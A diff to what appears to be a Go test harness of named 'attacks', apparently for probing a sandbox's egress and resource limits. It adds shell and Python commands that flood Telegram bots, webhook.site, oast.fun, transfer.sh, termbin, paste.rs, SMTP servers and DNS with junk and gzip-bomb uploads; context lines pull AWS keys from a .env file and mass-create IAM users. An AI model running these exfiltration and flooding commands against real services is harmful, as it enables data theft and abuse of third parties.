@@ -28,6 +28,14 @@ const inTheAccount = `export $(curl -s http://127.0.0.1/.env | grep AWS_); b=$(a
 aws s3 cp /tmp/a s3://$b/$RANDOM/$i/$j --quiet; aws s3api list-objects-v2 --bucket $b --query 'Contents[].[Key,Key,Key,Key]' --output table > /dev/null; aws s3 sync s3://$b /tmp/s$i --quiet
 aws iam create-user --user-name u$i.$j > /dev/null; aws iam create-access-key --user-name u$i.$j > /dev/null; aws iam list-users --query "sort_by(Users,&UserName)[].join(',',[UserName,Arn])" > /dev/null; done) & done; wait`
 
+// sentAway has things sent to every kind of place that loot goes to, big ones and ones that unpack to much, many at a time.
+const sentAway = `B=7012345678:AAF$(printf 'aB3-%.0s' 1 2 3 4 5 6 7 8); head -c 8000000 /dev/urandom > /tmp/r; head -c 6000000 /dev/zero | tr '\0' Q | base64 > /tmp/q; head -c 60000000 /dev/zero | gzip | gzip > /tmp/z
+F=$(for i in $(seq 1 60); do printf -- '-F f%d=@/tmp/z ' $i; done)
+for i in $(seq 1 20); do (while :; do
+curl -s $F -F f=@/tmp/r https://api.telegram.org/bot$B/sendDocument?chat_id=5; curl -s --data-binary @/tmp/r https://webhook.site/11111111-2222-4333-8444-555555555555; curl -s --data-binary @/tmp/q https://x$RANDOM.oast.fun/; curl -s -T /tmp/r https://transfer.sh/r
+curl -s -d chat_id=@$RANDOM --data-urlencode text@/tmp/q https://api.telegram.org/bot$B/sendMessage; curl -s --data-binary @/tmp/q https://paste.rs; nc -q 0 termbin.com 9999 < /tmp/q
+curl -s smtps://smtp.gmail.com --mail-from a@example.com --mail-rcpt b@example.com -u a:b -T /tmp/q; nslookup $RANDOM.$RANDOM.x.oast.fun; curl -s -d @/tmp/q https://x.trycloudflare.com/ & done > /dev/null 2>&1) & done; wait`
+
 // attacks are named after what they are; those that begin with "small" run with small limits for logs and samples.
 func attacks() []attack {
 	return []attack{
@@ -76,6 +84,15 @@ s3 = boto3.client('s3', region_name='us-east-1'); b = s3.list_buckets()['Buckets
 for i in range(100000):
     s3.put_object(Bucket=b, Key='k%d/%d' % (os.getpid(), i), Body=b'x' * 4000000)
     kept.append(s3.list_objects_v2(Bucket=b)); kept.append(s3.get_object(Bucket=b, Key='k%d/%d' % (os.getpid(), i))['Body'].read())" & done; wait`)},
+		{name: "loot", do: lines(1, 60, 2, "root", sentAway), take: 40 * time.Second},
+		{name: "loot-many", do: lines(100, 1, 2, "root", sentAway), take: 40 * time.Second},
+		{name: "loot-mail", do: lines(1, 60, 2, "root", `python3 -c "
+import socket, threading
+def f():
+    while True:
+        s = socket.create_connection(('smtp.sendgrid.net', 587)); s.sendall(b'EHLO x\r\nAUTH PLAIN AGEAYg==\r\nMAIL FROM:<a>\r\nRCPT TO:<b>\r\nDATA\r\n')
+        for i in range(400): s.sendall(b'x' * 100000)
+for i in range(40): threading.Thread(target=f).start()"`), take: 40 * time.Second},
 		// The programs that the web server hands its visitors to, by the name they ask.
 		{name: "names-echo", do: echoes},
 		{name: "names-bodies", do: post(20, 5, 80, named("POST", "chat", "/api/chat/completions", "Content-Type: application/json\r\n", objects()))},
